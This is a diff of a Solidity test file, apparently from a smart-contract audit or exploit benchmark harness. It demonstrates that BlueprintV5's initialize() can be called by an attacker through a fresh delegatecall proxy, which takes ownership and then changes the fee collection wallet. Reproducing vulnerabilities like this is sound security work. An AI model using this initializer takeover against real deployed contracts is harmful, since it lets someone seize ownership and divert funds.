@@ -1,28 +1,45 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../src/BlueprintV5.sol";
+
+contract SimpleProxy_230_L00_r1 {
+    address public implementation;
+
+    constructor(address _impl) {
+        implementation = _impl;
+    }
+
+    fallback() external payable {
+        address impl = implementation;
+        assembly {
+            calldatacopy(0, 0, calldatasize())
+            let result := delegatecall(gas(), impl, 0, calldatasize(), 0, 0)
+            returndatacopy(0, 0, returndatasize())
+            switch result
+            case 0 { revert(0, returndatasize()) }
+            default { return(0, returndatasize()) }
+        }
+    }
+}
 
 contract Exploit_230_L00_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
+        _impact("front_run", 1);
 
-        // Fresh deployment: initialize() is publicly callable before the legitimate initializer.
-        BlueprintV5 fresh = new BlueprintV5();
-        bytes memory initData = abi.encodeCall(BlueprintV5.initialize, ());
-        bool ok = _bypass("attackerInitializeFreshProxy", address(fresh), initData);
+        BlueprintV5 impl = new BlueprintV5();
+        SimpleProxy_230_L00_r1 proxy = new SimpleProxy_230_L00_r1(address(impl));
+
+        bytes memory data = abi.encodeWithSelector(BlueprintV5.initialize.selector);
+        bool ok = _bypass("attackerInitializesProxy", address(proxy), data);
         assertTrue(ok, "initialize bypass failed");
-        assertTrue(fresh.owner() != address(this), "owner was not taken by attacker");
 
-        // Explicit attacker demonstration: attacker becomes owner and can call onlyOwner setters.
-        BlueprintV5 fresh2 = new BlueprintV5();
-        address attacker = address(0xA77AC);
-        vm.prank(attacker);
-        fresh2.initialize();
-        assertEq(fresh2.owner(), attacker, "attacker not owner");
+        address owner = BlueprintV5(address(proxy)).owner();
+        assertTrue(owner != address(0) && owner != address(this), "attacker did not take ownership");
 
-        vm.prank(attacker);
-        fresh2.setFeeCollectionWalletAddress(address(0xBEEF));
-        assertEq(fresh2.feeCollectionWalletAddress(), address(0xBEEF), "onlyOwner setter failed");
+        vm.prank(owner);
+        BlueprintV5(address(proxy)).setFeeCollectionWalletAddress(address(0x1234));
+        assertEq(BlueprintV5(address(proxy)).feeCollectionWalletAddress(), address(0x1234));
     }
 }
